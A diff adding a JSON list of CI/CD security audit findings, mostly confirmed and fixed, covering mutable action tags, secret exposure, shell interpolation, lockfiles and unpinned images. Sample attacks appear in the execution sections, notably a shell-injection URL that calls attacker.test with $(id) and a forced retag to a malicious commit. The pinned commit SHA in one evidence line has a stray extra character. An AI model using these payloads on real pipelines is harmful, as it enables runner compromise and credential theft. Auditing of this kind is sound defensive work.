@@ -1,0 +1,731 @@
+[
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/actions/mutable-tags",
+    "title": "CI actions were resolved by mutable tags, so a retagged release could run new code with deploy and release credentials",
+    "description": "All 12 workflows referenced their actions by moving tags (actions/checkout@v4, amondnet/vercel-action@v42, supabase/setup-cli@v2, expo/expo-github-action@v9 and the rest) \u2014 85 references in total. A tag is a pointer its owner can move; a compromised or abandoned action repository can republish the tag and the next job runs that commit. The CD workflow hands VERCEL_TOKEN and GITHUB_TOKEN to amondnet/vercel-action, the mobile workflow hands EXPO_TOKEN to expo/expo-github-action, and the Supabase steps receive an access token in env.",
+    "root_cause": "Workflows trusted moving tags instead of immutable commit SHAs.",
+    "intended_behavior": "Every remote action is fetched from a 40-hex commit that cannot be repointed, with the human version kept in a comment for updates.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/cd.yml",
+        "line": 48,
+        "scope": "amondnet/vercel-action",
+        "description": "The production deploy step used the mutable v42 tag."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/cd.yml",
+        "line": 51,
+        "scope": "vercel-token",
+        "description": "The action receives VERCEL_TOKEN and the repository token."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/deploy-mobile.yml",
+        "line": 104,
+        "scope": "expo/expo-github-action",
+        "description": "The mobile release gives the v9 tag EXPO_TOKEN and the Supabase public env."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/cd.yml",
+        "line": 48,
+        "description": "Fixed: the action is pinned to commit de09aeaac2ace6599ec9b11ef87558759a496bac4 with '# v42'."
+      },
+      {
+        "file": ".github/workflows/ci.yml",
+        "line": 17,
+        "description": "Fixed example: checkout pinned to 11d5960a326750d5838078e36cf38b85af677262."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 56,
+        "description": "New gate fails any uses: that is not a 40-hex SHA; on the base it reported 85 unpinned references."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The action owner's account or release process is compromised, or a tag is retargeted."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Someone who can publish or retag a release in an action repository used by the workflows.",
+      "payloads": [
+        "git tag -f v42 <malicious-commit> && git push --force origin v42"
+      ],
+      "instructions": [
+        "Retag v42 in the action repository to a commit that reads the job environment.",
+        "Wait for the next CD or mobile run on main.",
+        "The next job executes the new commit with VERCEL_TOKEN or EXPO_TOKEN."
+      ],
+      "observed_result": "Source-level: on the base, each step resolved a tag, so the retag would be picked up on the next run. On the fixed head every uses: is a 40-hex commit; the new gate reports 0 unpinned references. No live workflow was triggered with a malicious action."
+    },
+    "remediation": {
+      "strategy": "Pin every remote action to a full commit SHA and keep the version in a comment so Dependabot can still propose updates. Add the regression gate to the PR gates.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/cd.yml",
+          "fixed_code": "- uses: amondnet/vercel-action@de09aeac2ace6599ec9b11ef87558759a496bac4 # v42"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "It requires control of an action repository or its release process."
+      },
+      "impact": {
+        "score": "high",
+        "reason": "The changed action runs with production deploy, release or repository tokens."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The references and the credentials passed to them are explicit in source; the base gate counted 85."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "ci/cd/default-token-scope",
+    "title": "The CD workflow leaves the repository token scope to the repository default",
+    "description": "cd.yml declares no permissions block, so GITHUB_TOKEN carries whatever the repository default is, and the Vercel action receives that token. If the default is read/write, a compromised action or a modified step has more repository authority than the deploy needs.",
+    "claimed_root_cause": "The workflow relies on an unstated repository default instead of declaring the deploy's minimum token scope.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/cd.yml",
+        "line": 37,
+        "scope": "actions/checkout",
+        "description": "No permissions block precedes the jobs."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/cd.yml",
+        "line": 51,
+        "scope": "github-token",
+        "description": "The same token is passed to the Vercel action."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/cd.yml",
+        "line": 37,
+        "description": "The workflow has no top-level or job-level permissions; every other deploy workflow now declares contents: read."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 38,
+        "description": "cd.yml is deliberately exempt from the gate because the action's required scopes are unknown."
+      }
+    ],
+    "blockers": [
+      "The repository's default workflow token permission (Settings \u2192 Actions \u2192 General) is not in source.",
+      "The exact GITHUB_TOKEN scopes amondnet/vercel-action needs (deployments/statuses) are not established locally."
+    ],
+    "validation_plan": {
+      "deployment": "Owner reads Settings \u2192 Actions \u2192 General \u2192 Workflow permissions for this repository and the Vercel action's documented token scopes, then sets an explicit least-privilege permissions block on the CD workflow."
+    }
+  },
+  {
+    "verdict": "needs_validation",
+    "fingerprint": "ci/ci/e2e-secret-exposure",
+    "title": "The E2E job carries Supabase service credentials in a pull_request workflow without an environment in source",
+    "description": "ci.yml runs the e2e job on pull_request when the E2E_ENABLED variable is true and passes E2E_SUPABASE_*, E2E_SERVICE_ROLE_KEY and E2E credentials as job env. A same-repository PR can edit the workflow in its branch and print those values; whether a protected environment or repository policy prevents that is not visible in source.",
+    "claimed_root_cause": "A secret-bearing job is reachable from a pull_request workflow without an environment protection boundary in source.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/ci.yml",
+        "line": 224,
+        "scope": "if: vars.E2E_ENABLED",
+        "description": "The job runs on PRs when the variable is true."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/ci.yml",
+        "line": 228,
+        "scope": "SUPABASE_SERVICE_ROLE_KEY",
+        "description": "The service role key and E2E password are job env."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/ci.yml",
+        "line": 228,
+        "description": "Secrets are directly in the job env; no environment: key is present in the job."
+      },
+      {
+        "file": ".github/workflows/ci.yml",
+        "line": 224,
+        "description": "The gate is a repository variable, not a branch or environment rule."
+      }
+    ],
+    "blockers": [
+      "Whether E2E_* are scoped to a protected GitHub environment with required reviewers.",
+      "Whether only trusted maintainers can push branches to this repository."
+    ],
+    "validation_plan": {
+      "deployment": "Owner checks Settings \u2192 Environments for an e2e/protected environment and its secrets, then either scopes E2E_* there or restricts the job to push/workflow_dispatch."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/dast/target-interpolation",
+    "title": "DAST interpolated deployment and dispatch URLs into a shell script instead of passing them through the environment",
+    "description": "The Resolve target URL step wrote ${{ github.event.deployment_status.target_url }}, ${{ github.event.deployment.payload.web_url }} and ${{ inputs.target_url }} directly inside double-quoted shell assignments. An event payload or dispatch input containing a double quote and a command substitution ends the quote and runs on the runner, which holds security-events: write and can publish SARIF.",
+    "root_cause": "Event and input expressions were templated into the run script rather than exported as environment values.",
+    "intended_behavior": "Event and input data reaches the script only as quoted environment variables, never as script text.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/dast.yml",
+        "line": 36,
+        "scope": "DEPLOY_TARGET env",
+        "description": "The fixed path passes the target URL as an environment value."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/dast.yml",
+        "line": 41,
+        "scope": "URL=\"$DEPLOY_TARGET\"",
+        "description": "The script reads the quoted variable; the base assigned the raw expression instead."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/dast.yml",
+        "line": 70,
+        "scope": "zap-baseline.py -t",
+        "description": "The resolved URL is handed to the scanner."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/dast.yml",
+        "line": 33,
+        "description": "Fixed: EVENT_NAME, DEPLOY_TARGET, DEPLOY_WEB_URL and INPUT_TARGET are declared under env."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 83,
+        "description": "New gate fails any run: block that interpolates github.event or inputs; on the base it reported the DAST block."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "A deployment_status payload or a workflow_dispatch input carries shell metacharacters."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A party able to influence a deployment status payload or an operator dispatching the workflow.",
+      "payloads": [
+        "target_url = https://example.test\"; curl -s https://attacker.test/$(id) ; echo \""
+      ],
+      "instructions": [
+        "Trigger the DAST workflow with a target value containing a quote and a command.",
+        "The base run: script breaks out of the assignment and executes the injected command."
+      ],
+      "observed_result": "Source-level: the base file interpolated the expressions in the run script; the fixed head only reads quoted env variables. No live workflow was dispatched with that payload."
+    },
+    "remediation": {
+      "strategy": "Move every event/input expression used by a run step into env: and reference it quoted in the script; keep the gate that refuses new interpolation.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/dast.yml",
+          "fixed_code": "env:\n  DEPLOY_TARGET: ${{ github.event.deployment_status.target_url }}\n  INPUT_TARGET: ${{ inputs.target_url }}\nrun: |\n  URL=\"$DEPLOY_TARGET\""
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "The value is normally a Vercel-generated URL; a crafted payload or dispatch is needed."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Code execution on a runner with security-events write and access to the repository checkout."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The interpolation is explicit in the base file and the gate reproduces it statically."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/deploy-preview/non-frozen-lockfile",
+    "title": "The PR preview workflow installed dependencies without the committed lockfile",
+    "description": "All three deploy-preview jobs ran pnpm install --no-frozen-lockfile. On a pull_request workflow this lets the tested dependency tree diverge from pnpm-lock.yaml (and lets a PR with a stale lockfile pass), so the preview and its typecheck/test results do not prove the tree that would merge.",
+    "root_cause": "The install command opted out of lockfile enforcement.",
+    "intended_behavior": "CI installs exactly the committed lockfile; a mismatch fails the job.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/deploy-preview.yml",
+        "line": 34,
+        "scope": "pnpm install",
+        "description": "The typecheck job now installs with --frozen-lockfile; the base did not."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/deploy-preview.yml",
+        "line": 52,
+        "scope": "pnpm install",
+        "description": "The test job."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/deploy-preview.yml",
+        "line": 76,
+        "scope": "pnpm install",
+        "description": "The deploy job."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/deploy-preview.yml",
+        "line": 34,
+        "description": "Fixed: --frozen-lockfile in all three jobs."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 64,
+        "description": "New gate fails any --no-frozen-lockfile; the base had four (three here, one in sbom)."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "data_state",
+        "description": "The PR changes package.json or pnpm-lock.yaml."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "A contributor whose PR edits dependencies.",
+      "payloads": [
+        "package.json adds a dependency and the lockfile is not updated"
+      ],
+      "instructions": [
+        "Open the PR.",
+        "The base preview resolves the new dependency at install time and the tests pass against a tree that is not in the lockfile."
+      ],
+      "observed_result": "Source-level: the base command lacked --frozen-lockfile; the fixed head uses it in all three jobs. No PR was run."
+    },
+    "remediation": {
+      "strategy": "Use --frozen-lockfile in every CI install; the gate refuses the flag's absence.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/deploy-preview.yml",
+          "fixed_code": "run: pnpm install --frozen-lockfile"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "Any dependency-changing PR reaches this path."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "The divergence is visible in review; it weakens the guarantee that CI tested the merged tree."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The flag is explicit in the workflow."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/docker/mutable-base-image",
+    "title": "The production image was built from a mutable node:22-alpine tag",
+    "description": "Both Dockerfile stages used node:22-alpine without a digest. The tag moves with every Node patch and can be repointed; the production image would change without a repository commit, and a poisoned base image would ship the app's runtime.",
+    "root_cause": "The base image was referenced by tag only.",
+    "intended_behavior": "The base image is pinned by digest and updated deliberately.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": "apps/web/Dockerfile",
+        "line": 5,
+        "scope": "FROM node:22-alpine",
+        "description": "The builder stage used the moving tag."
+      },
+      {
+        "kind": "propagation",
+        "file": "apps/web/Dockerfile",
+        "line": 26,
+        "scope": "FROM node:22-alpine",
+        "description": "The runner stage used it too."
+      },
+      {
+        "kind": "sink",
+        "file": "apps/web/Dockerfile",
+        "line": 46,
+        "scope": "CMD node apps/web/server.js",
+        "description": "The runtime that ships to production comes from that base."
+      }
+    ],
+    "evidence": [
+      {
+        "file": "apps/web/Dockerfile",
+        "line": 5,
+        "description": "Fixed: node:22-alpine@sha256:1314fb30... on both stages."
+      },
+      {
+        "file": "apps/web/Dockerfile",
+        "line": 26,
+        "description": "Fixed: same digest on the runner."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 113,
+        "description": "New gate requires a digest on every non-stage FROM."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The upstream node:22-alpine image or tag is replaced."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Someone able to publish a poisoned node:22-alpine image or retag it.",
+      "payloads": [
+        "Push a modified image to node:22-alpine"
+      ],
+      "instructions": [
+        "Replace the tag.",
+        "The next docker build (CI boot, container scan, production image) uses it."
+      ],
+      "observed_result": "Source-level: the base FROM lines had no digest; the fixed head pins the current multi-arch digest. No image was pulled."
+    },
+    "remediation": {
+      "strategy": "Pin the base image by digest and refresh it through a reviewed change (Dependabot can propose it).",
+      "code_changes": [
+        {
+          "file_name": "apps/web/Dockerfile",
+          "fixed_code": "FROM node:22-alpine@sha256:1314fb30ec37592d5845e5a160d522c0e680972aa534549940b8d73bde88481a AS base"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "Requires upstream compromise or a deliberate retag."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "The production runtime is affected, but the change is visible in image digests and scanning."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The FROM lines are explicit."
+    }
+  },
+  {
+    "verdict": "rejected",
+    "fingerprint": "ci/fork/pull-request-target",
+    "title": "Fork pull requests can run a secret-bearing workflow or a pull_request_target checkout",
+    "description": "A candidate claimed fork PRs can reach repository secrets through the CI workflows.",
+    "claimed_root_cause": "A pull_request_target trigger or an unguarded secret-bearing job lets fork code run with credentials.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/ci.yml",
+        "line": 1,
+        "scope": "on: pull_request",
+        "description": "The PR workflows use pull_request, not pull_request_target."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/deploy-mobile.yml",
+        "line": 89,
+        "scope": "build job guard",
+        "description": "Credential-bearing mobile builds run only on push/dispatch with the production environment."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/dast.yml",
+        "line": 1,
+        "description": "No workflow uses pull_request_target; the new gate refuses it."
+      },
+      {
+        "file": ".github/workflows/deploy-mobile.yml",
+        "line": 86,
+        "description": "The build job is guarded by event name and the production environment."
+      }
+    ],
+    "reason": "GitHub withholds repository secrets from pull_request runs opened from forks, and the credential-bearing mobile build is push/dispatch-only; the fork-validation job is secret-free. No pull_request_target exists. The claim does not establish a fork-to-secret path."
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/sbom/unpinned-generator",
+    "title": "The release SBOM workflow executed the latest cyclonedx-npm from npm with a contents-write token",
+    "description": "sbom.yml runs on v* tags with contents: write and installed with pnpm install --no-frozen-lockfile, then ran npx --yes @cyclonedx/cyclonedx-npm without a version. npx fetches and executes the newest published package at run time, so a compromised release of that package (or a dependency) would run inside a release job with write access to the repository.",
+    "root_cause": "A build-time tool was fetched at latest instead of pinned, and the install did not use the committed lockfile.",
+    "intended_behavior": "The SBOM generator is a pinned version and the dependency tree is the committed lockfile.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/sbom.yml",
+        "line": 32,
+        "scope": "npx --yes @cyclonedx/cyclonedx-npm",
+        "description": "The base fetched the latest generator at run time."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/sbom.yml",
+        "line": 29,
+        "scope": "pnpm install",
+        "description": "The base installed with --no-frozen-lockfile, allowing resolution outside the lock."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/sbom.yml",
+        "line": 5,
+        "scope": "permissions: contents: write",
+        "description": "The job can write repository contents and release assets."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/sbom.yml",
+        "line": 32,
+        "description": "Fixed: @cyclonedx/cyclonedx-npm@7.0.1."
+      },
+      {
+        "file": ".github/workflows/sbom.yml",
+        "line": 29,
+        "description": "Fixed: --frozen-lockfile."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 64,
+        "description": "New gate fails any --no-frozen-lockfile in a workflow; the base had four."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "A new or compromised @cyclonedx/cyclonedx-npm release is published."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Someone who can publish a malicious version of the SBOM generator or one of its dependencies.",
+      "payloads": [
+        "npm publish @cyclonedx/cyclonedx-npm@latest (compromised build)"
+      ],
+      "instructions": [
+        "Publish the package.",
+        "Create a v* tag in the repository.",
+        "The release job runs the new package with contents: write."
+      ],
+      "observed_result": "Source-level: the base used npx --yes without a version in a contents: write job; the fixed head pins 7.0.1 and installs frozen. No package was published."
+    },
+    "remediation": {
+      "strategy": "Pin the generator version and install from the committed lockfile; the hardening gate refuses non-frozen installs.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/sbom.yml",
+          "fixed_code": "run: pnpm install --frozen-lockfile\nrun: npx --yes @cyclonedx/cyclonedx-npm@7.0.1 --output-file sbom.json"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "It requires a compromised npm release of a small generator."
+      },
+      "impact": {
+        "score": "medium",
+        "reason": "Code runs in a release job that can write contents and attach assets."
+      },
+      "overall_severity": "medium"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The unpinned npx call and the write permission are three lines of source."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/scanners/mutable-images",
+    "title": "The SAST and DAST scanners ran from mutable container tags",
+    "description": "semgrep.yml used returntocorp/semgrep:latest and dast.yml used ghcr.io/zaproxy/zaproxy:stable. Both jobs run on pull_request/deployment events with security-events: write, so a retagged image would execute its own code in the job and could upload arbitrary SARIF.",
+    "root_cause": "Scanner containers were referenced by moving tags.",
+    "intended_behavior": "The scanner image is immutable (tag plus digest).",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/semgrep.yml",
+        "line": 21,
+        "scope": "container.image",
+        "description": "The job container used :latest on the base."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/semgrep.yml",
+        "line": 26,
+        "scope": "semgrep --config",
+        "description": "The image runs the scanner with the checkout mounted."
+      },
+      {
+        "kind": "sink",
+        "file": ".github/workflows/dast.yml",
+        "line": 70,
+        "scope": "ghcr.io/zaproxy/zaproxy",
+        "description": "The DAST container used :stable on the base."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/semgrep.yml",
+        "line": 21,
+        "description": "Fixed: returntocorp/semgrep:1.187.0@sha256:0c8dfa7a..."
+      },
+      {
+        "file": ".github/workflows/dast.yml",
+        "line": 70,
+        "description": "Fixed: ghcr.io/zaproxy/zaproxy:stable@sha256:d0fa70b1..."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 104,
+        "description": "New gate requires a digest on both scanner images; the base had neither."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "third_party_dependency",
+        "description": "The scanner project or registry tag is compromised or retagged."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Someone who can push a new image to the scanner tag.",
+      "payloads": [
+        "docker push returntocorp/semgrep:latest (malicious image)"
+      ],
+      "instructions": [
+        "Push the image.",
+        "Open a PR; the semgrep job pulls and runs it with security-events write."
+      ],
+      "observed_result": "Source-level: the base used moving tags; the fixed head pins both by digest. No malicious image was pulled."
+    },
+    "remediation": {
+      "strategy": "Pin scanner images by digest and keep the version tag for readability; the gate requires it.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/semgrep.yml",
+          "fixed_code": "image: returntocorp/semgrep:1.187.0@sha256:0c8dfa7aa1ca8c50233ec9110e8cd88d139dedd603d56507493f74c6f4b3e062"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "low",
+        "reason": "It requires control of the scanner image tag."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "The job can publish SARIF and read the checkout, but holds no repository secrets."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "Both image references are explicit."
+    }
+  },
+  {
+    "verdict": "confirmed",
+    "fingerprint": "ci/toolchain/deno-floating",
+    "title": "The Deno test job floated on v2.x instead of the version the suites were validated against",
+    "description": "ci.yml asked setup-deno for deno-version: v2.x, so the Deno runtime changed silently between runs. The Deno tests cover the payment webhook and shared auth/billing helpers, where a runtime change can alter behaviour or fail without a repository change.",
+    "root_cause": "A floating major version was used for a build/test toolchain.",
+    "intended_behavior": "The Deno CLI version is pinned like Node, pnpm and the Supabase CLI.",
+    "trace": [
+      {
+        "kind": "entrypoint",
+        "file": ".github/workflows/ci.yml",
+        "line": 263,
+        "scope": "deno-version",
+        "description": "The base requested v2.x."
+      },
+      {
+        "kind": "propagation",
+        "file": ".github/workflows/ci.yml",
+        "line": 267,
+        "scope": "deno test",
+        "description": "The tests run on whatever 2.x the action resolves."
+      },
+      {
+        "kind": "sink",
+        "file": "supabase/functions/payment-webhook/index.test.ts",
+        "line": 1,
+        "scope": "payment webhook tests",
+        "description": "The runtime-dependent suite."
+      }
+    ],
+    "evidence": [
+      {
+        "file": ".github/workflows/ci.yml",
+        "line": 263,
+        "description": "Fixed: deno-version: v2.9.8."
+      },
+      {
+        "file": "scripts/verify-ci-hardening.mjs",
+        "line": 1,
+        "description": "The CI hardening gate does not cover this directly; it is recorded here and in the report."
+      }
+    ],
+    "conditions": [
+      {
+        "kind": "environmental_dependency",
+        "description": "A new Deno 2.x release becomes the latest for the floating range."
+      }
+    ],
+    "execution": {
+      "attacker_perspective": "Not attacker-driven; a reproducibility and supply-chain drift issue.",
+      "payloads": [
+        "deno-version: v2.x"
+      ],
+      "instructions": [
+        "Run the Deno job on two dates; different runtimes may be installed."
+      ],
+      "observed_result": "Source-level: the base asked for v2.x; the fixed head pins 2.9.8, the current stable release at audit time."
+    },
+    "remediation": {
+      "strategy": "Pin the Deno CLI version and bump it with the Node/pnpm pins.",
+      "code_changes": [
+        {
+          "file_name": ".github/workflows/ci.yml",
+          "fixed_code": "with: { deno-version: v2.9.8 }"
+        }
+      ]
+    },
+    "severity": {
+      "likelihood": {
+        "score": "medium",
+        "reason": "Every CI run after a Deno release changes the runtime."
+      },
+      "impact": {
+        "score": "low",
+        "reason": "A runtime drift fails or changes a test; no direct data exposure."
+      },
+      "overall_severity": "low"
+    },
+    "confidence": {
+      "score": "high",
+      "reason": "The version range is explicit."
+    }
+  }
+]
